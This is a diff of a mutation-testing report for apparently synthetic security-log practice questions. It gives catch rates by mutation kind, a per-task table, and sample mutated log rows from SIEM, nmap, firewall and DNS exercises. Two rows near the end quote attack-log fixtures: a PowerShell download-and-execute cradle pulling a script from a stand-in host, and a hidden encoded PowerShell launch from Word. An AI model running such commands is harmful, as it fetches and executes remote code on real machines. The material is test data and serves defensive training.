@@ -19,9 +19,9 @@ claim visible (one of twelve spray attempts with a different source IP, a shifte
 on a row whose outcome no answer depends on): the result is still a valid PBQ, so no text-only check can flag it; they
 are counted in the raw rate only.
 
-**Load-bearing: 1987/1997 caught (99.5%).** By kind: key 100.0% (930/930); ip 100.0% (48/48); timestamp 100.0% (26/26); status – (0/0); rule – (0/0); name 100.0% (23/23); line 98.5% (129/131); evidence 96.9% (253/261); fact 100.0% (578/578).
+**Load-bearing: 1982/1992 caught (99.5%).** By kind: key 100.0% (930/930); ip 100.0% (53/53); timestamp 100.0% (26/26); status – (0/0); rule – (0/0); name 100.0% (23/23); line 98.3% (118/120); evidence 97.0% (255/263); fact 100.0% (577/577).
 
-**Raw (all mutants): 3958/5244 caught (75.5%).** By kind: key 100.0% (930/930); ip 52.7% (286/543); timestamp 82.9% (496/598); status 26.7% (24/90); rule 91.1% (82/90); name 46.7% (285/610); line 87.1% (767/881); evidence 55.3% (508/919); fact 99.5% (580/583).
+**Raw (all mutants): 3962/5244 caught (75.6%).** By kind: key 100.0% (930/930); ip 52.7% (286/543); timestamp 83.1% (497/598); status 26.7% (24/90); rule 83.3% (75/90); name 47.4% (289/610); line 87.2% (768/881); evidence 55.9% (514/919); fact 99.3% (579/583).
 
 Cells: raw caught/applied (load-bearing caught/load-bearing).
 
@@ -30,9 +30,9 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | siem-auth | 30/30 (30/30) | 22/30 (6/6) | 30/30 (16/16) | – | – | 15/30 | 28/30 (14/14) | 17/30 (10/10) | 30/30 (30/30) |
 | siem-beacon | 30/30 (30/30) | 14/30 | 27/30 (1/1) | – | – | 18/25 | 29/30 (6/6) | 21/30 (15/15) | 29/30 (29/29) |
 | siem-dns | 30/30 (30/30) | 18/30 | 29/30 | – | – | 23/30 (2/2) | 27/30 (7/7) | 24/30 (13/13) | 29/30 (29/29) |
-| recon-nmap | 30/30 (30/30) | 30/30 | – | – | – | 0/30 | 30/30 | 10/30 (7/7) | 30/30 (30/30) |
-| recon-scan | 30/30 (30/30) | 22/30 | 29/30 | – | 26/30 | – | 25/30 | 12/30 (2/2) | 30/30 (29/29) |
-| recon-surface | 30/30 (30/30) | 0/30 | – | – | – | 26/30 | 24/30 (15/15) | 25/30 (23/23) | – |
+| recon-nmap | 30/30 (30/30) | 30/30 | – | – | – | 7/30 | 29/30 (3/3) | 16/30 (9/9) | 29/30 (28/28) |
+| recon-scan | 30/30 (30/30) | 22/30 (5/5) | 30/30 | – | 19/30 | – | 27/30 | 20/30 (14/14) | 30/30 (30/30) |
+| recon-surface | 30/30 (30/30) | 0/30 | – | – | – | 23/30 | 24/30 (1/1) | 17/30 (11/11) | – |
 | win-ps | 30/30 (30/30) | 21/21 (21/21) | 30/30 | – | – | 18/30 | 30/30 (3/3) | 11/30 (4/4) | 30/30 (30/30) |
 | win-service | 30/30 (30/30) | – | 30/30 | – | – | 0/30 | 28/30 | 10/30 (2/2) | 30/30 (30/30) |
 | win-proc | 30/30 (30/30) | – | 0/30 | – | – | 13/30 | 25/30 | 17/30 | – |
@@ -106,27 +106,28 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | siem-dns | evidence | `siem-dns@8/1/2` | task verdict: evidence A:21 moved to A:38 |
 | siem-dns | evidence | `siem-dns@8/4/3` | task who: evidence B:3 moved to B:4 |
 | siem-dns | fact | `siem-dns@8/7/3` | task verdict reason: 10.20.30.125 sends 11 unique labels of 36 or more characters under update-review => 10.20.30.250 sends 11 unique labels of 36 or more characters under update-review |
-| recon-nmap | name | `recon-nmap@7/1/1` | A:20: Nmap scan report for web09.corp.example (172.20.4.245) => Nmap scan report for web09.corp.examplex (172.20.4.245) |
-| recon-nmap | name | `recon-nmap@7/1/2` | B:4: sql07.corp.example  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp => sql07.corp.examplex  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp |
-| recon-nmap | evidence | `recon-nmap@7/1/1` | task insecure: evidence A:24 moved to A:1 |
-| recon-nmap | evidence | `recon-nmap@7/1/2` | task db: evidence A:17 moved to A:27 |
-| recon-scan | ip | `recon-scan@6/1/3` | A:6: Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.128 DST=172.20.104.104 LEN=60 TTL=64 PROTO=TCP SPT=56496 DPT=9102 SYN => Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT= |
-| recon-scan | ip | `recon-scan@6/2/1` | A:3: Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2 SRC=192.0.2.123 DST=172.20.104.189 LEN=60 TTL=49 PROTO=TCP SPT=45910 DPT=3389 SYN => Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2  |
-| recon-scan | timestamp | `recon-scan@6/10/2` | A:21: Jun 18 15:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.66 DST=172.20.104.167 LEN=60 TTL=128 PROTO=TCP SPT=45778 DPT=443 SYN => Jun 18 22:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT= |
-| recon-scan | rule | `recon-scan@6/2/1` | A:11: Sep 22 09:17:21 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.104.96 LEN=60 TTL=64 PROTO=TCP SPT=45816 DPT=9102 SYN => Sep 22 09:17:21 fw-core kernel: DROP: IN=eth1 OUT=eth |
-| recon-scan | rule | `recon-scan@6/2/2` | A:5: Feb 19 14:08:19 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.104.50 LEN=60 TTL=64 PROTO=TCP SPT=57844 DPT=9102 SYN => Feb 19 14:08:19 fw-core kernel: DROP: IN=eth1 OUT=eth2 |
-| recon-scan | line | `recon-scan@6/1/3` | A:22 replaced by a copy of A:19 |
-| recon-scan | line | `recon-scan@6/7/3` | C:9 replaced by a copy of C:5 |
-| recon-scan | evidence | `recon-scan@6/1/2` | task source: evidence A:11 moved to A:21 |
-| recon-scan | evidence | `recon-scan@6/1/3` | task benign: evidence A:28 moved to A:16 |
-| recon-surface | ip | `recon-surface@7/1/1` | A:3: intranet-gw.meridianretail.example  A      203.0.113.196                          resolves  CT log       2024-05-12 => intranet-gw.meridianretail.example  A      203.0.113.235                     |
-| recon-surface | ip | `recon-surface@7/1/2` | A:10: grafana.meridianretail.example      A      203.0.113.98                           resolves  CT log       2024-11-29 => grafana.meridianretail.example      A      203.0.113.137                    |
-| recon-surface | name | `recon-surface@7/1/2` | A:3: temp-upload.meridianretail.example  A      203.0.113.100                          resolves  CT log       2024-09-08 => temp-upload.meridianretail.examplex  A      203.0.113.100                    |
-| recon-surface | name | `recon-surface@7/3/2` | A:4: dev-test.northwind-health.example     A      203.0.113.148                                  resolves  Passive DNS  2025-07-09 => dev-test.northwind-health.examplex     A      203.0.113.148        |
-| recon-surface | line | `recon-surface@7/1/1` | A:3 replaced by a copy of A:9 |
-| recon-surface | line | `recon-surface@7/1/3` | A:3 replaced by a copy of A:6 |
-| recon-surface | evidence | `recon-surface@7/3/2` | task sources: evidence A:4 moved to A:8 |
-| recon-surface | evidence | `recon-surface@7/4/1` | task authorize: evidence A:4 moved to A:9 |
+| recon-nmap | name | `recon-nmap@8/1/1` | A:19: web48.corp.example   172.18.22.181  8080/tcp  open      http           Apache Tomcat 10.1.15                                         - => web48.corp.examplex   172.18.22.181  8080/tcp  open      |
+| recon-nmap | name | `recon-nmap@8/1/2` | A:30: sql41.corp.example   192.168.50.138  1433/tcp  open      ms-sql-s       Microsoft SQL Server 2019 15.00.2000                          - => sql41.corp.examplex   192.168.50.138  1433/tcp  open    |
+| recon-nmap | line | `recon-nmap@8/8/3` | A:8 replaced by a copy of A:26 |
+| recon-nmap | evidence | `recon-nmap@8/1/2` | task unapproved: evidence A:32 moved to A:44 |
+| recon-nmap | evidence | `recon-nmap@8/1/3` | task cred: evidence A:45 moved to A:29 |
+| recon-nmap | fact | `recon-nmap@8/8/3` | task unapproved explanation u-10.60.5.192-5432: Unusual, but Exhibit C lists 5432/tcp for 10.60.5.192. => Unusual, but Exhibit C lists 5432/tcp for 10.60.5.64. |
+| recon-scan | ip | `recon-scan@7/1/3` | A:38: May 19 13:07:14 fw-core kernel: DROP: IN=eth1 OUT=eth1 SRC=172.18.22.138 DST=172.18.22.179 LEN=60 TTL=64 PROTO=TCP SPT=56880 DPT=53 SYN => May 19 13:07:14 fw-core kernel: DROP: IN=eth1 OUT=eth1  |
+| recon-scan | ip | `recon-scan@7/2/3` | A:7: Jul  2 13:11:08 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=10.40.12.42 DST=10.40.112.237 LEN=60 TTL=128 PROTO=TCP SPT=51527 DPT=443 SYN => Jul  2 13:11:08 fw-core kernel: ACCEPT: IN=eth1 OUT=et |
+| recon-scan | rule | `recon-scan@7/1/3` | A:15: May 19 13:05:39 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.18.22.206 DST=172.18.122.245 LEN=60 TTL=128 PROTO=TCP SPT=54357 DPT=9102 SYN => May 19 13:05:39 fw-core kernel: DROP: IN=eth1 OUT |
+| recon-scan | rule | `recon-scan@7/2/3` | A:7: Jul  2 13:11:08 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=10.40.12.42 DST=10.40.112.237 LEN=60 TTL=128 PROTO=TCP SPT=51527 DPT=443 SYN => Jul  2 13:11:08 fw-core kernel: DROP: IN=eth1 OUT=eth2 |
+| recon-scan | line | `recon-scan@7/2/2` | B:10 replaced by a copy of B:4 |
+| recon-scan | line | `recon-scan@7/5/3` | B:7 replaced by a copy of B:6 |
+| recon-scan | evidence | `recon-scan@7/3/2` | task pcap: evidence B:8 moved to B:5 |
+| recon-scan | evidence | `recon-scan@7/4/1` | task class: evidence A:1 moved to A:22 |
+| recon-surface | ip | `recon-surface@8/1/1` | A:10: ftp-v2.meridianretail.example         A      203.0.113.236                              Passive DNS  2024-04-12  2025-08-10 => ftp-v2.meridianretail.example         A      203.0.113.25           |
+| recon-surface | ip | `recon-surface@8/1/2` | A:3: docs.pinecrest-edu.example           A      198.51.100.223                          Passive DNS  2022-06-12  2025-01-12 => docs.pinecrest-edu.example           A      198.51.100.12                |
+| recon-surface | name | `recon-surface@8/3/1` | A:10: webinar.northwind-health.example   CNAME  northwind-health-webinar.edge.cdnvendor.test   Passive DNS  2024-06-01  2025-05-10 => webinar.northwind-health.examplex   CNAME  northwind-health-webina |
+| recon-surface | name | `recon-surface@8/4/2` | C:5: promo.northwind-health.example     Campaign site, decommissioned last year => promo.northwind-health.examplex     Campaign site, decommissioned last year |
+| recon-surface | line | `recon-surface@8/1/3` | A:8 replaced by a copy of A:11 |
+| recon-surface | line | `recon-surface@8/2/2` | A:3 replaced by a copy of A:17 |
+| recon-surface | evidence | `recon-surface@8/1/2` | task takeover: evidence A:37 moved to A:38 |
+| recon-surface | evidence | `recon-surface@8/1/3` | task sources: evidence A:8 moved to A:28 |
 | win-ps | name | `win-ps@4/1/3` | A:11: 2025-11-07T10:02:16Z       WS-FIN-070  PowerShell  4104     rosa.haddad   ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://assets-relay.test/s.ps1') => 2025-11-07T10:02:16Z     |
 | win-ps | name | `win-ps@4/2/1` | A:7: 2025-02-13 13:31:53  WS-HR-014  Security    4688     yusuf.kowalski  New process: powershell.exe \| Parent: WINWORD.EXE \| Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA |
 | win-ps | evidence | `win-ps@4/1/2` | task exec: evidence A:11 moved to A:23 |
